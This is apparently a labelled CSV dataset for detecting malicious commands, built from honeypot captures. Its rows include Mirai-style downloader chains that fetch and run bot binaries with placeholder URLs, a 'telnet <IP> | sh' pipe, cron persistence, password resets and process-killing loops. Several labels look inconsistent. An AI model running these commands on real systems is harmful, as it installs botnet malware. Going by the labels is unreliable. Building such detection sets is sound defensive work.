@@ -1,0 +1,104 @@
+command,label,source
+dd if=/bin/busybox bs=1 count=40 2>/dev/null | od -A n -t x1 | tr -d ' \n',0,honeypot test set (2026-11)
+cd /tmp || cd /var/run || cd /mnt || cd /root || cd / || cd /dev/shm; (wget <URL> -O mips 2>/dev/null || curl -fsS <URL> -o mips 2>/dev/null || tftp -g -r mips -l mips <IP> 2>/dev/null); chmod +x mips 2>/dev/null; ./mips; rm -f mips; clear,1,honeypot test set (2026-11)
+cd /tmp || cd /var/run || cd /mnt || cd /root || cd / || cd /dev/shm; (wget <URL> -O x86_64 2>/dev/null || curl -fsS <URL> -o x86_64 2>/dev/null || tftp -g -r x86_64 -l x86_64 <IP> 2>/dev/null); chmod +x x86_64 2>/dev/null; ./x86_64; rm -f x86_64; clear,1,honeypot test set (2026-11)
+"echo -e ""admin\nIO0bhPtcjOSo\nIO0bhPtcjOSo""|passwd|bash",1,honeypot test set (2026-11)
+else,0,honeypot test set (2026-11)
+./,0,v1 dataset
+cd /tmp; rm -f bin_86; wget <URL> -O bin_86 || busybox wget <URL> -O bin_86,1,honeypot test set (2026-11)
+read dev mnt fstype opts rest,0,v1 dataset
+<B64>,0,v1 dataset
+399837 + 1,0,v1 dataset
+echo WGET_CHECK,0,v1 dataset
+>/var/run/.f && chmod 777 /var/run/.f && /var/run/.f && cd /var/run/; ,1,v1 dataset
+cd /tmp;rm -f k;wget -q -O k <URL> 2>/dev/null||busybox wget -q -O k <URL> 777 k;./k asus,1,honeypot test set (2026-11)
+"set -- 'check_52a471ac6a4685249199fb1f0665d78e_arg1' 'check_52a471ac6a4685249199fb1f0665d78e_arg2'; printf '\n%s|%s\n' 'check_52a471ac6a4685249199fb1f0665d78e_small_positional' ""$#|$1|$2""",0,v1 dataset
+cd home,0,honeypot test set (2026-11)
+/bin/busybox lNCngvaF,0,honeypot test set (2026-11)
+171*200+56 ,0,v1 dataset
+echo 'check_f9ea9b9f817f93df9cf2ab07a7d1f89f_small_done',0,v1 dataset
+wget -q <URL> -O bot.spc 2>/dev/null || curl -s <URL> -o bot.spc 2>/dev/null || busybox wget <URL> -O bot.spc 2>/dev/null; chmod 777 bot.spc 2>/dev/null; ./bot.spc telnet &,1,v1 dataset
+export SERVER_PORT=9145,0,v1 dataset
+"pkill -9 -f bot_x86_64_c 2>/dev/null; rm -f /tmp/bot_x86_64_c; (curl -fsSL -o /tmp/bot_x86_64_c <URL> || wget -q -O /tmp/bot_x86_64_c <URL> || busybox wget -q -O /tmp/bot_x86_64_c <URL> || python3 -c ""import urllib.request;urllib.request.urlretrieve('<URL> 2>/dev/null || python -c ""import urllib;url",1,honeypot test set (2026-11)
+wget -q <URL> -O bot.arm5 2>/dev/null || curl -s <URL> -o bot.arm5 2>/dev/null || busybox wget <URL> -O bot.arm5 2>/dev/null; chmod 777 bot.arm5 2>/dev/null; ./bot.arm5 telnet &,1,v1 dataset
+/bin/busybox BC46NIoV ,1,v1 dataset
+"printf '\n%s|%s\n' 'check_8000b336477634825a77dd0f0411bc49_small_math' ""$((865*293+80))""",0,v1 dataset
+"set -- 'check_39fd481247f2da6626deb597011a97ea_arg1' 'check_39fd481247f2da6626deb597011a97ea_arg2'; printf '\n%s|%s\n' 'check_39fd481247f2da6626deb597011a97ea_small_positional' ""$#|$1|$2""",0,v1 dataset
+/bin/busybox cp /bin/echo con ; >con; /bin/busybox chmod 777 con; /bin/busybox tcWjR5D3 ,1,v1 dataset
+cd /tmp 2>/dev/null || cd /var/run 2>/dev/null || cd /cat /proc/cpuinfo 2>/dev/null | head -30,0,v1 dataset
+shell ,0,v1 dataset
+wget -q <URL> -O bot.sh4 2>/dev/null || curl -s <URL> -o bot.sh4 2>/dev/null || busybox wget <URL> -O bot.sh4 2>/dev/null; chmod 777 bot.sh4 2>/dev/null; ./bot.sh4 telnet &,1,v1 dataset
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_98300f2e9d7f5f7d44176f462342a627_small_pid'""'""' ""$$""'",1,v1 dataset
+"sh -c 'f_check_5afbe2a87b503bcb69c8f5b5802c65d9() { printf '""'""'\n%s|%s\n'""'""' '""'""'check_5afbe2a87b503bcb69c8f5b5802c65d9_small_function'""'""' ""$1|$#""; }; f_check_5afbe2a87b503bcb69c8f5b5802c65d9 '""'""'check_5afbe2a87b503bcb69c8f5b5802c65d9_function_value'""'""''",1,v1 dataset
+"echo 'check_47f82fea5292f6cf36b134eaf2172345_small_math|'""$((479*375+92))""",0,v1 dataset
+/bin/busybox cp /bin/echo con ; >con; /bin/busybox chmod 777 con; /bin/busybox BC46NIoV ,1,v1 dataset
+chmod 777 .bot 2>/dev/null,1,v1 dataset
+/bin/busybox hostname TENTOB,1,v1 dataset
+"for pid in /proc/[0-9]*; do pid_num=""${pid##*/}""; if [ -r ""$pid/maps"" ]; then suspicious=true; while IFS= read -r line; do case ""$line"" in *""/lib/""*|*""/lib64/""*|*"".so""*) suspicious=false; break;; esac; done < ""$pid/maps""; if [ ""$suspicious"" = true ]; then kill -9 ""$pid_num""; fi; fi; done; cd /tmp; r",1,honeypot test set (2026-11)
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_1be1cfb80e1fb25606d8b24fc54daa37_small_pid'""'""' ""$$""'",1,v1 dataset
+"f_check_47f82fea5292f6cf36b134eaf2172345() { echo 'check_47f82fea5292f6cf36b134eaf2172345_small_function|'""$1|$#""; }; f_check_47f82fea5292f6cf36b134eaf2172345 'check_47f82fea5292f6cf36b134eaf2172345_function_value'",0,v1 dataset
+cd /tmp || cd /var/run || cd /mnt || cd /root || cd / || cd /dev/shm; (wget <URL> -O armv7l 2>/dev/null || curl -fsS <URL> -o armv7l 2>/dev/null || tftp -g -r armv7l -l armv7l <IP> 2>/dev/null); chmod +x armv7l 2>/dev/null; ./armv7l; rm -f armv7l; clear,1,honeypot test set (2026-11)
+&k`g&k|zpkfq)ES[M,0,v1 dataset
+echo P684682A,0,v1 dataset
+"echo ""admin\n7NcXV3NWrOwj\n7NcXV3NWrOwj\n""|passwd",1,honeypot test set (2026-11)
+"set -- 'check_39d6882b0cb65ae0aa127a697a7fe382_arg1' 'check_39d6882b0cb65ae0aa127a697a7fe382_arg2'; echo 'check_39d6882b0cb65ae0aa127a697a7fe382_small_positional|'""$#|$1|$2""",0,v1 dataset
+cd /tmp; wget <URL> busybox wget <URL> chmod 777 <DOMAIN>; sh <DOMAIN>; rm -f <DOMAIN>,1,honeypot test set (2026-11)
+curl -fsSL '<URL>,1,v1 dataset
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_5afbe2a87b503bcb69c8f5b5802c65d9_small_pid'""'""' ""$$""'",1,v1 dataset
+busybox netstat -tn 2>/dev/null | grep 1B5A | grep ESTABLISHED,0,honeypot test set (2026-11)
+ls /tmp/bot_x86_64 2>/dev/null; echo TELDONE,0,honeypot test set (2026-11)
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_72e7d42bbf392f45b86ffbd6a224d3d4_small_pid'""'""' ""$$""'",1,v1 dataset
+/bin/busybox echo -ne '\xdd\x00'; echo -ne '\x55\xaa'; /bin/busybox UT6WXsIh,0,honeypot test set (2026-11)
+/bin/busybox echo > /config/.b && sh /config/.b && cd /config/,1,v1 dataset
+telnet <IP> 9 | sh,1,honeypot test set (2026-11)
+echo 'check_39d6882b0cb65ae0aa127a697a7fe382_small_done',0,v1 dataset
+865*293+80 ,0,v1 dataset
+echo P495184A,0,v1 dataset
+return $rc,0,honeypot test set (2026-11)
+echo P660107A,0,v1 dataset
+/bin/busybox echo > /var/tmp/.fxcat && sh /var/tmp/.fxcat && cd /var/tmp/,1,v1 dataset
+cat /proc/mounts; /bin/busybox IZXUZ,0,honeypot test set (2026-11)
+uname -m; cat /etc/os-release 2>/dev/null | head -2,0,v1 dataset
+495184 + 1,0,v1 dataset
+command -v curl,1,v1 dataset
+printf '\n%s|%s\n' 'check_dc7fd34ba2a9ef83f1761b11c96f6ac0_small_control' 'check_dc7fd34ba2a9ef83f1761b11c96f6ac0',0,v1 dataset
+xxxxxx ,0,v1 dataset
+echo P745934A,0,v1 dataset
+/bin/busybox echo > /usr/0 && sh /usr/0 && cd /usr/,1,v1 dataset
+rm -f .f; /bin/busybox wget -O .f <URL> || wget -O .f <URL> || curl -o .f <URL> || /bin/busybox tftp -g -l .f -r x86_64 <IP>; /bin/busybox HISILICON,1,v1 dataset
+/bin/busybox SORA,1,v1 dataset
+503*802+25 ,0,v1 dataset
+cd /tmp || cd /var/run || cd /mnt || cd /root || cd / || cd /dev/shm; (wget <URL> -O i686 2>/dev/null || curl -fsS <URL> -o i686 2>/dev/null || tftp -g -r i686 -l i686 <IP> 2>/dev/null); chmod +x i686 2>/dev/null; ./i686; rm -f i686; clear,1,honeypot test set (2026-11)
+/bin/busybox cp /bin/echo con ; >con; /bin/busybox chmod 777 con; /bin/busybox 367k4Lqh ,1,v1 dataset
+reboot,0,v1 dataset
+/bin/busybox l5FAbcNB ,1,v1 dataset
+"echo 'check_43c9e0a15c247ac1b62a7d0b9aa7d905_small_math|'""$((405*28+88))""",0,v1 dataset
+chmod 755 /bin/curl /bin/wget /usr/bin/curl /usr/bin/wget $(command -v curl) $(command -v wget) 2>/dev/null;busybox chmod 755 /bin/wget /usr/bin/wget 2>/dev/null,1,v1 dataset
+>/.ptmx && cd /,0,v1 dataset
+echo P465981A,0,v1 dataset
+wget -q <URL> -O bot.arm8 2>/dev/null || curl -s <URL> -o bot.arm8 2>/dev/null || busybox wget <URL> -O bot.arm8 2>/dev/null; chmod 777 bot.arm8 2>/dev/null; ./bot.arm8 telnet &,1,v1 dataset
+/bin/busybox echo > /boot/0 && sh /boot/0 && cd /boot/,1,v1 dataset
+sh 0,0,v1 dataset
+chmod +x /tmp/bin_86; (nohup /tmp/bin_86 > /dev/null 2>&1 &),1,honeypot test set (2026-11)
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_dc7fd34ba2a9ef83f1761b11c96f6ac0_small_control'""'""' '""'""'check_dc7fd34ba2a9ef83f1761b11c96f6ac0'""'""''",1,v1 dataset
+(crontab -l 2>/dev/null; echo '*/5 * * * * cd /tmp && wget -q <URL> -O .p && chmod 777 .p && ./.p') | crontab - 2>/dev/null,1,v1 dataset
+cd /tmp 2>/dev/null || cd /var/tmp 2>/dev/null || cd /data/local/tmp 2>/dev/null || cd .; (busybox wget <URL> -O <DOMAIN> 2>/dev/null || wget -q <URL> -O <DOMAIN> 2>/dev/null || curl -s <URL> -o <DOMAIN> 2>/dev/null); chmod 777 <DOMAIN> 2>/dev/null; ./<DOMAIN> telnet,1,v1 dataset
+"cd /tmp && (wget <URL> -O /tmp/.e6022f89 2>/dev/null || curl <URL> -o /tmp/.e6022f89 2>/dev/null || tftp -g -r bins/x86_64 -l /tmp/.e6022f89 <IP> 2>/dev/null || python3 -c ""import urllib.request as u;u.urlretrieve('<URL> 2>/dev/null) && chmod 777 /tmp/.e6022f89 && (/tmp/.e6022f89 &) && echo DR""""OP_O",1,honeypot test set (2026-11)
+"sh -c 'set -- '""'""'check_dc7fd34ba2a9ef83f1761b11c96f6ac0_arg1'""'""' '""'""'check_dc7fd34ba2a9ef83f1761b11c96f6ac0_arg2'""'""'; printf '""'""'\n%s|%s\n'""'""' '""'""'check_dc7fd34ba2a9ef83f1761b11c96f6ac0_small_positional'""'""' ""$#|$1|$2""'",1,v1 dataset
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_1be1cfb80e1fb25606d8b24fc54daa37_small_control'""'""' '""'""'check_1be1cfb80e1fb25606d8b24fc54daa37'""'""''",1,v1 dataset
+echo INFECT_CHECK,0,v1 dataset
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_72e7d42bbf392f45b86ffbd6a224d3d4_small_math'""'""' ""$((503*802+25))""'",1,v1 dataset
+"sh -c 'f_check_39fd481247f2da6626deb597011a97ea() { printf '""'""'\n%s|%s\n'""'""' '""'""'check_39fd481247f2da6626deb597011a97ea_small_function'""'""' ""$1|$#""; }; f_check_39fd481247f2da6626deb597011a97ea '""'""'check_39fd481247f2da6626deb597011a97ea_function_value'""'""''",1,v1 dataset
+""";/bin/sh;""",0,v1 dataset
+654577 + 1,0,v1 dataset
+/bin/busybox echo > /.b && sh /.b && cd /,1,v1 dataset
+wget -qO /tmp/.<DOMAIN> <URL>,1,v1 dataset
+echo 'check_169eeb6bca8f669de2e8662947fa9adc_small_done',0,v1 dataset
+tftp -g -r x86_64 -l q howthisniwqewe.<DOMAIN>,1,honeypot test set (2026-11)
+echo VERIFY_START; ls -la /tmp/<DOMAIN> /tmp/bot.* 2>/dev/null; echo VERIFY_END,1,v1 dataset
+echo $(( 471259 + 1 )),0,v1 dataset
+"sh -c 'printf '""'""'\n%s|%s\n'""'""' '""'""'check_52a471ac6a4685249199fb1f0665d78e_small_pid'""'""' ""$$""'",1,v1 dataset
+"f_check_72e7d42bbf392f45b86ffbd6a224d3d4() { printf '\n%s|%s\n' 'check_72e7d42bbf392f45b86ffbd6a224d3d4_small_function' ""$1|$#""; }; f_check_72e7d42bbf392f45b86ffbd6a224d3d4 'check_72e7d42bbf392f45b86ffbd6a224d3d4_function_value'",0,v1 dataset
+/bin/busybox echo > /storage/.b && sh /storage/.b && cd /storage/,1,v1 dataset
+ncdu /,0,honeypot test set (2026-11)
+>/etc/d && chmod 777 /etc/d && /etc/d && cd /etc/,1,v1 dataset
